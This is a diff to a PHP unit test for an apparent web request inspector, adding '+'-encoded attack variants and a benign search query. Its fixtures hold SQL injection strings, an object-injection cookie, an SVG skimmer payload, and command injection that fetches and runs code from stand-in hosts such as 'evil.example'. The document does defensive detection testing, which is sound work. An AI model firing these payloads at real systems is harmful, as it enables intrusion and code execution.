@@ -45,6 +45,12 @@ class RequestInspectorTest extends TestCase
             'sensitive file' => [S::SURFACE_QUERY, 'f=app/etc/env.php', 'TRV-002'],
             'object injection' => [S::SURFACE_COOKIE, 'x=O:8:"stdClass":1:{s:1:"a";i:1;}', 'DES-001'],
             'sqli union with comment' => [S::SURFACE_QUERY, "id=1'%20UNION/**/SELECT%20password%20FROM%20admin_user--", 'SQL-001'],
+            // Query strings are form-encoded: a literal '+' means a space to the application (and to
+            // PHP's own $_GET), same as %20, but rawurldecode() alone leaves '+' untouched. Space-as-'+'
+            // versions of the same two payloads, confirming the \s+-dependent branches aren't dodged
+            // just by picking the other, equally common way to encode a space in a query string.
+            'sqli union, space encoded as + not %20' => [S::SURFACE_QUERY, 'q=1+UNION+SELECT+username,password+FROM+admin_user', 'SQL-001'],
+            "sqli or-equals, space encoded as + not %20" => [S::SURFACE_QUERY, "id=1'+OR+'1'='1", 'SQL-001'],
             'sqli time based' => [S::SURFACE_BODY, '{"email":"a@b.c\' AND SLEEP(5)-- "}', 'SQL-001'],
             'svg onload skimmer' => [S::SURFACE_POST, 'review=<svg/onload=fetch("//x.y")>', 'XSS-001'],
             'script tag' => [S::SURFACE_QUERY, 'q=%3Cscript%3Ealert(1)%3C/script%3E', 'XSS-001'],
@@ -52,6 +58,7 @@ class RequestInspectorTest extends TestCase
             'scanner ua' => [S::SURFACE_HEADER, 'HTTP_USER_AGENT: sqlmap/1.8#stable', 'RCN-002'],
             'polyshell shell access' => [S::SURFACE_PATH, '/media/custom_options/quote/a/b/x.php', 'RCN-003'],
             'command injection' => [S::SURFACE_POST, 'name=x; curl -s http://evil/x | sh', 'CMD-001'],
+            'command injection via query, space encoded as +' => [S::SURFACE_QUERY, 'x=test%3B+wget+http://evil.example/x', 'CMD-001'],
         ];
     }
 
@@ -73,6 +80,9 @@ class RequestInspectorTest extends TestCase
             [S::SURFACE_QUERY, 'q=coffee filter (paper)&product_list_order=price'],
             [S::SURFACE_QUERY, 'q=medieval (costume)'],
             [S::SURFACE_QUERY, 'q=union jack t-shirt select size'],
+            // '+' is converted to a space for signature matching on this surface; make sure an
+            // ordinary search query that is full of them doesn't turn into a false positive.
+            [S::SURFACE_QUERY, 'q=audio+system+%2B+subwoofer+(black)&price_from=100'],
             [S::SURFACE_POST, "review=I'd buy it again - 5/5. Select size from the options; works great!"],
             [S::SURFACE_POST, 'login[username]=jane.o\'reilly@example.com&login[password]=P@ss{word}1!'],
             [S::SURFACE_BODY, '{"query":"{ products(filter: {sku: {eq: \"24-MB01\"}}) { items { name sku price_range { minimum_price { final_price { value } } } } } }"}'],
